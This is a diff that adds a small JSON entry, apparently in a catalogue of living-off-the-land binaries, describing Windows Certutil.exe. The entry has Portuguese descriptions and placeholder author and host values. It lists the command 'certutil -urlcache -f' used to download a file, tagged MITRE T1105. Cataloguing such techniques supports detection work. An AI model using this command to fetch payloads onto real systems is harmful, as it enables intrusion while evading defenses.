@@ -1,0 +1,23 @@
+[
+ {
+  "Name": "Certutil.exe",
+  "Description": "Utilit\u00e1rio de certificados.",
+  "Author": "x",
+  "Commands": [
+   {
+    "Command": "certutil -urlcache -f http://x/a a",
+    "Description": "baixa",
+    "Usecase": "download",
+    "Category": "Download",
+    "Privileges": "User",
+    "MitreID": "T1105",
+    "OperatingSystem": "Windows"
+   }
+  ],
+  "Full_Path": [
+   {
+    "Path": "C:\\Windows\\System32\\certutil.exe"
+   }
+  ]
+ }
+]
